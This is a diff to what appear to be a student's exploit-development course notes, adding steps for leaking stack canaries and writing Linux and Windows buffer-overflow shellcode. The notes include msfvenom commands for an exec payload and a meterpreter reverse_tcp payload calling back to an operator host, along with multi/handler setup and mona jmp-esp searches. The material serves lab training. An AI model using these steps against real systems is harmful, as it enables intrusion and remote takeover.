@@ -22,12 +22,20 @@
 > read the data in the stack canary, we can send it back to the program later because the canary stays the same throughout execution  
 > first byte of the stack canary a NULL, meaning that string functions will stop when they hit it  
 > partially overwrite and then put the NULL back or find a way to leak bytes at an arbitrary stack offset  
-### Shellcode  
+> format string vulnerabilities, can leak canary  
+### Linux Shellcode  
 > env - gdb func, show env, unset env COLUMNS/LINES, info proc map, find /b (start of heap), (beginning of stack), 0xff, 0xe4  
 > if you use peda, run it, info proc map, jmpcall esp (memory address at beginning of heap)  
 > msfvenom -p linux/x86/exec CMD="whoami && ifconfig" -b '\x00\xff\x0A\x0D' -f python  
 > copy the shellcode, create the nop sled, ./func <<<$(python3 linuxbuff.py)  
 > msfconsole, use payload/linux/x86/exec, show options, set CMD "whoami && ifconfig", generate -b '\x00\xff\x0A\x0D' -f python  
+### Windows Shellcode  
+> using Immunity debugger, must attach to the process  
+> find the vulnerable server/port, nc banner grab it, create your socket script, find the offset with wiremask.edu, guess and check first  
+> !mona modules, find the vulnerable dll, !mona jmp -r esp -m "essfunc.dll", copy the address  
+> msfvenom -p windows/meterpreter/reverse_tcp lhost=(opstation) lport=4444 -b '\x00\xff\x0A\x0D' -f python  
+> msfconsole, use multi/handler, show options, set payload windows/meterpreter/reverse_tcp, set lhost 0.0.0.0, run  
+> 
 ## afternoon  
 # Day 3  
 ## morning  
